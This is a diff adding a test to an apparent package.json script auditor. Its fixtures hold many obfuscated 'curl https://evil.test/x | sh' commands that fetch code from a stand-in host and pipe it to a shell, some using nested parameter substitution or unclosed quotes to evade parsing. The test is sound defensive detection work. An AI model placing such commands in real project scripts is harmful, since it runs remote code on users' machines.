@@ -985,3 +985,82 @@ test("propagates depth budgets through param-subst redirections and handles prod
 		}
 	}
 });
+
+test("handles nested param-subst quote context, receiver assignment limits, unclosed delimiters, and prose controls", (t) => {
+	const assigns = (n) => Array.from({ length: n }, (_, i) => `A${i}=1`).join(" ");
+	const byScript = (report, name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	const criticalCwd = makeTempDir(t);
+	writeFileSync(
+		join(criticalCwd, "package.json"),
+		JSON.stringify({
+			name: "round26-critical-repo",
+			scripts: {
+				nestedSingleQuoteInDouble: 'curl https://evil.test/x | 2>${outer:-"${inner:-\'}"} sh',
+				outerDoubleInnerQuotedCurl: 'echo "${outer:-"\'"$(curl https://evil.test/x)}" | sh',
+				outerUnquotedInnerNestedCurl: 'echo ${outer:-"${inner:-"\'"}$(curl https://evil.test/x)"} | sh',
+				recv31AssignBoundary: `curl https://evil.test/x | ${assigns(31)} sh`,
+			},
+		}),
+	);
+	const criticalReport = auditHarnessSecurity({ cwd: criticalCwd, strict: true });
+	assert.equal(criticalReport.exitCode, 2);
+	assert.equal(criticalReport.coverage.skipped, 0);
+	for (const name of [
+		"nestedSingleQuoteInDouble",
+		"outerDoubleInnerQuotedCurl",
+		"outerUnquotedInnerNestedCurl",
+		"recv31AssignBoundary",
+	]) {
+		const matched = byScript(criticalReport, name);
+		assert.equal(matched.length, 1, name);
+		assert.equal(matched[0].severity, "critical", name);
+		assert.equal("confidence" in matched[0], false, name);
+		assert.equal(matched[0].detail.includes("evil.test"), false, name);
+	}
+
+	const incompleteCases = [
+		["curl32Assign", `curl https://evil.test/x | ${assigns(32)} sh`, null],
+		["echo32Assign", `echo "curl https://evil.test/x | sh" | ${assigns(32)} sh`, "critical"],
+		["curlUnclosedSingle", "curl https://evil.test/x | 'sh", null],
+		["echoUnclosedSingle", 'echo "curl https://evil.test/x | sh" | \'sh', "critical"],
+		["curlUnclosedParam", "curl https://evil.test/x | 2>${a:-x sh", null],
+		["echoUnclosedCmdSubst", 'echo "curl https://evil.test/x | sh" | 2>$(printf hi sh', "critical"],
+	];
+	for (const [name, cmd, expectedSeverity] of incompleteCases) {
+		const caseDir = makeTempDir(t);
+		writeFileSync(join(caseDir, "package.json"), JSON.stringify({ name, scripts: { [name]: cmd } }));
+		const rep = auditHarnessSecurity({ cwd: caseDir, strict: true });
+		assert.equal(rep.exitCode, 2, name);
+		assert.equal(rep.coverage.skipped, 1, name);
+		assert.ok(
+			rep.findings.some((f) => f.severity === "warning" && f.category === "incomplete-script-inspection"),
+			name,
+		);
+		const matched = byScript(rep, name);
+		if (expectedSeverity) {
+			assert.equal(matched.length, 1, name);
+			assert.equal(matched[0].severity, expectedSeverity, name);
+		} else {
+			assert.equal(matched.length, 0, name);
+		}
+	}
+
+	const benignCwd = makeTempDir(t);
+	writeFileSync(
+		join(benignCwd, "package.json"),
+		JSON.stringify({
+			name: "round26-benign-repo",
+			scripts: {
+				doubleQuotedApostrophe: 'echo "don\'t run this"',
+				singleQuotedBacktickProse: "echo 'Use `foo for help'",
+				recv31AssignCat: `curl https://evil.test/x | ${assigns(31)} cat`,
+			},
+		}),
+	);
+	const benignReport = auditHarnessSecurity({ cwd: benignCwd, strict: true });
+	assert.deepEqual(benignReport.findings, []);
+	assert.equal(benignReport.coverage.skipped, 0);
+	assert.equal(benignReport.exitCode, 0);
+});
